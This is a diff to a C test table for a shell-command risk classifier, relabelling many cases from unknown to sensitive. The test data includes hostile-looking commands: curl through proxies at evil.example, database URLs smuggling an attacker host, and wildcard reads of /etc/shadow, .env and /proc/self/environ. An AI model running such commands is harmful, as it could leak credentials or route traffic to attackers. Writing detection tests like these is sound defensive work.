@@ -48,10 +48,10 @@ static const R3Row r3_rows[] = {
     { "curl -sx evil.example:3128 http://localhost/", CMD_READ, 0 },
     { "curl --connect-to localhost:80:evil.example:80 http://localhost/", CMD_READ, 0 },
     { "curl --resolve localhost:80:203.0.113.5 http://localhost/", CMD_READ, 0 },
-    { "curl --socks5 evil.example:1080 http://localhost/", CMD_UNKNOWN, 0 },
-    { "curl --preproxy evil.example:1080 http://localhost/", CMD_UNKNOWN, 0 },
-    { "curl --dns-servers 203.0.113.5 http://localhost/", CMD_UNKNOWN, 0 },
-    { "curl -K /tmp/cfg http://localhost/", CMD_UNKNOWN, 0 },
+    { "curl --socks5 evil.example:1080 http://localhost/", CMD_SENSITIVE, 0 },
+    { "curl --preproxy evil.example:1080 http://localhost/", CMD_SENSITIVE, 0 },
+    { "curl --dns-servers 203.0.113.5 http://localhost/", CMD_SENSITIVE, 0 },
+    { "curl -K /tmp/cfg http://localhost/", CMD_SENSITIVE, 0 },
     { "ping -c1 d.evil.example -I 127.0.0.1", CMD_READ, 0 },
     { "ping -c1 d.evil.example localhost", CMD_READ, 0 },
     { "wget -qO- http://localhost/ evil.example", CMD_WRITE, 0 },
@@ -61,12 +61,12 @@ static const R3Row r3_rows[] = {
     { "systemctl status {-H,evil.example}", CMD_READ, 0 },
     { "kubectl get pods {--server=evil.example,-A}", CMD_READ, 0 },
     { "helm list {--kube-apiserver,evil:6443}", CMD_READ, 0 },
-    { "kubectl get {secrets,pods} -o yaml", CMD_UNKNOWN, 1 },
-    { "ls {//evil/share,x}", CMD_UNKNOWN, 1 },
+    { "kubectl get {secrets,pods} -o yaml", CMD_SENSITIVE, 1 },
+    { "ls {//evil/share,x}", CMD_SENSITIVE, 1 },
     /* 4: -f is not a value-taking letter */
     { "kubectl logs -fs evil.example:6443 pod", CMD_READ, 0 },
     /* 5: an escape between the backslashes */
-    { "ls \\`\\evil\\share", CMD_UNKNOWN, 1 },
+    { "ls \\`\\evil\\share", CMD_SENSITIVE, 1 },
     /* 6, 8: assignments */
     { "printf -v PROMPT_COMMAND 'touch /tmp/p'", CMD_WRITE, 0 },
     { "echo ${PROMPT_COMMAND:=touch /tmp/p}", CMD_WRITE, 0 },
@@ -76,19 +76,19 @@ static const R3Row r3_rows[] = {
     { "export PAGER+=less", CMD_WRITE, 0 },
     { "printf -v LANG x", CMD_READ, 0 },
     /* 7: database URLs */
-    { "redis-cli -u redis://localhost/0@evil.example GET k", CMD_UNKNOWN, 0 },
-    { "redis-cli -u 'redis://localhost#@evil.example' GET k", CMD_UNKNOWN, 0 },
-    { "psql 'postgres://localhost?@evil.example/db' -c \"select 1\"", CMD_UNKNOWN, 0 },
-    { "psql 'postgres://localhost/db?service=evil' -c \"select 1\"", CMD_UNKNOWN, 0 },
-    { "mongosh 'mongodb://localhost#@evil.example/x' --eval \"db.x.find()\"", CMD_UNKNOWN, 0 },
-    { "mongosh 'mongodb://localhost/x?proxyHost=evil.example' --eval \"db.x.find()\"", CMD_UNKNOWN, 0 },
-    { "mongosh mongodb+srv://localhost/x --eval \"db.x.find()\"", CMD_UNKNOWN, 0 },
+    { "redis-cli -u redis://localhost/0@evil.example GET k", CMD_SENSITIVE, 0 },
+    { "redis-cli -u 'redis://localhost#@evil.example' GET k", CMD_SENSITIVE, 0 },
+    { "psql 'postgres://localhost?@evil.example/db' -c \"select 1\"", CMD_SENSITIVE, 0 },
+    { "psql 'postgres://localhost/db?service=evil' -c \"select 1\"", CMD_SENSITIVE, 0 },
+    { "mongosh 'mongodb://localhost#@evil.example/x' --eval \"db.x.find()\"", CMD_SENSITIVE, 0 },
+    { "mongosh 'mongodb://localhost/x?proxyHost=evil.example' --eval \"db.x.find()\"", CMD_SENSITIVE, 0 },
+    { "mongosh mongodb+srv://localhost/x --eval \"db.x.find()\"", CMD_SENSITIVE, 0 },
     /* minor */
     { "redis-cli CONFIG GET maxmemory requirepass", CMD_WRITE, 1 },
     { "redis-cli CONFIG GET maxmemory masterauth", CMD_WRITE, 1 },
-    { "cat /etc/shad*", CMD_UNKNOWN, 1 },
-    { "cat .en?", CMD_UNKNOWN, 1 },
-    { "cat /proc/self/enviro?", CMD_UNKNOWN, 1 },
+    { "cat /etc/shad*", CMD_SENSITIVE, 1 },
+    { "cat .en?", CMD_SENSITIVE, 1 },
+    { "cat /proc/self/enviro?", CMD_SENSITIVE, 1 },
     /* false positives: no UNC marker */
     { "find . -printf '%p\\\\n'", CMD_READ, 0 },
     { "find . -regex '.*\\\\.c'", CMD_READ, 0 },
@@ -147,7 +147,7 @@ int test_r3_caret_on_the_unknown_ruleset(void) {
     };
     int bad = 0;
     for (int i = 0; words[i]; i++)
-        if (!r3_check(words[i], CMD_PLATFORM_UNKNOWN, CMD_UNKNOWN, 1)) bad++;
+        if (!r3_check(words[i], CMD_PLATFORM_UNKNOWN, CMD_SENSITIVE, 1)) bad++;
     if (!r3_check("kubectl get pods --ser^ver=evil.example", CMD_PLATFORM_UNKNOWN, CMD_READ, 0)) bad++;
     ASSERT_EQ(bad, 0);
     TEST_END();
@@ -174,17 +174,17 @@ int test_r3_a_cut_argument_marks(void) {
         o = (size_t)snprintf(buf, 4096, "kubectl get pods -");
         for (int i = 0; i < 170; i++) buf[o++] = 'A';
         snprintf(buf + o, 4096 - o, "s evil");
-        if (!r3_check(buf, plats[k], CMD_UNKNOWN, 1)) bad++;
+        if (!r3_check(buf, plats[k], CMD_SENSITIVE, 1)) bad++;
 
         o = (size_t)snprintf(buf, 4096, "kubectl get ");
         for (int i = 0; i < 33; i++) o = r3_appendf(buf, 4096, o, "pods,");
         snprintf(buf + o, 4096 - o, "secrets -o yaml");
-        if (!r3_check(buf, plats[k], CMD_UNKNOWN, 1)) bad++;
+        if (!r3_check(buf, plats[k], CMD_SENSITIVE, 1)) bad++;
 
         o = (size_t)snprintf(buf, 4096, "grep -E '(");
         for (int i = 0; i < 170; i++) buf[o++] = 'z';
         snprintf(buf + o, 4096 - o, ")|password' f");
-        if (!r3_check(buf, plats[k], CMD_UNKNOWN, 1)) bad++;
+        if (!r3_check(buf, plats[k], CMD_SENSITIVE, 1)) bad++;
     }
     free(buf);
     ASSERT_EQ(bad, 0);
